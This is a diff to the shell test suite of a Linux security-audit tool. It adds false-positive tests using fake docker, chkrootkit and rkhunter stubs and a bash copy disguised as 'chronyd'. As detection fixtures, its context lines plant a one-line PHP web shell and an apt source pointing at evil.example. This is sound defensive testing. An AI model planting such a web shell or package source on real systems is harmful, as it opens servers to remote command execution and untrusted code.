@@ -159,7 +159,7 @@ rm -f /etc/security-audit/notify.env
 
 title "detection"
 reset_calls
-cp /bin/sleep /tmp/sleepy && /tmp/sleepy 300 & SP=$!
+cp /bin/bash /tmp/sleepy && /tmp/sleepy -c "sleep 300; :" & SP=$!   # bash: a renamed uutils sleep refuses to run
 mkdir -p /etc/apt/sources.list.d && echo "deb http://evil.example/ x main" > /etc/apt/sources.list.d/evil.list
 mkdir -p /var/www/html && echo '<?php system($_GET["c"]);' > /var/www/html/shell.php
 conf WEB_ROOTS /var/www
@@ -263,6 +263,63 @@ STATE_DIRECTORY=/var/lib/security-login-alert timeout 30 security-login-alert >/
 check "known IP not flagged again" not sent "first login from this IP"
 conf LOGIN_ALERTS no
 check "disabled service exits 0" bash -c 'security-login-alert | grep -q "not yes"'
+
+title "scanner false positives"
+cat > /usr/local/bin/docker <<'EOF'
+#!/bin/bash
+t=$(cat /tmp/fake/task)
+case "$1 ${2:-}" in
+  "info "*) exit 0;;
+  "ps -q") echo abc123;;
+  "ps --format") printf 'web.1.%s\tweb:latest\t\n' "$t";;
+  "inspect --format") echo "/web.1.$t|web:latest|sha256:aaaa|false||bridge|";;
+esac
+EOF
+cat > /usr/local/bin/chkrootkit <<'EOF'
+#!/bin/bash
+echo "Checking \`date'... INFECTED"
+echo "Checking \`savelog'... INFECTED"
+echo "WARNING: Possible Linux BPFDoor Malware installed:"
+echo "/proc/1/stack"
+echo "eth0: PACKET SNIFFER(/usr/sbin/chronyd[1], /usr/sbin/chronyd[$(cat /tmp/fake/snifpid 2>/dev/null || echo 1)])"
+EOF
+cat > /usr/local/bin/rkhunter <<'EOF'
+#!/bin/bash
+echo "Warning: The SSH configuration option 'PermitRootLogin' has not been set."
+echo "         The default value may be 'yes', to allow root access."
+EOF
+chmod +x /usr/local/bin/docker /usr/local/bin/chkrootkit /usr/local/bin/rkhunter
+echo t8xlvab3ny6ypyp501z9c7m0y > "$FAKE/task"
+conf CHKROOTKIT yes; conf RKHUNTER yes
+sed -i '1i PermitRootLogin no' /etc/ssh/sshd_config
+audit; security-audit ack >/dev/null 2>&1
+echo 4peozyj07mxsce6c5bztrqbfv > "$FAKE/task"
+reset_calls; audit
+check "swarm task restart is not a docker change" test "$(json 'len(d["changed_sections"])')" = 0
+check "swarm task id dropped from the snapshot" grep -qx "/web.1 web:latest sha256:aaaa .*" /var/lib/security-audit/current.state
+check "unmodified chkrootkit hits are not critical" not sent "chkrootkit reported"
+check "they are noted in the report" has /var/log/security-audit/latest.txt "flagged INFECTED but unmodified"
+check "BPFDoor hit on a packaged program is a note" has /var/log/security-audit/latest.txt "BPFDoor backdoor: pid 1 "
+check "sniffer hit on a packaged program is a note" has /var/log/security-audit/latest.txt "packet sniffer: pid 1 "
+check "packaged hits raise no warning" not sent "chkrootkit: possible"
+# Malware named after a system daemon: judged by its real executable, not its name.
+cp /bin/bash /usr/local/bin/chronyd
+/usr/local/bin/chronyd -c "sleep 300; :" & FAKEPID=$!
+sleep 1; echo "$FAKEPID" > "$FAKE/snifpid"
+reset_calls; audit
+check "unpackaged 'chronyd' sniffer is a warning" sent "possible packet sniffer in pid $FAKEPID"
+kill "$FAKEPID" 2>/dev/null; rm -f /usr/local/bin/chronyd "$FAKE/snifpid"
+check "rkhunter PermitRootLogin warning not counted" not sent "rkhunter reported"
+echo "# tampered" >> "$WHICH"
+reset_calls; audit
+check "modified flagged program stays critical" sent "chkrootkit reported 1 infection"
+cp -p /tmp/which.bak "$WHICH"
+sed -i 's/^PermitRootLogin no$/PermitRootLogin prohibit-password/' /etc/ssh/sshd_config
+reset_calls; audit
+check "rkhunter warning counted when root login is allowed" sent "rkhunter reported 1 warning"
+sed -i '1d' /etc/ssh/sshd_config
+rm -f /usr/local/bin/docker /usr/local/bin/chkrootkit /usr/local/bin/rkhunter
+conf CHKROOTKIT no; conf RKHUNTER no
 
 title "uninstall"
 ./uninstall.sh >/tmp/out 2>&1
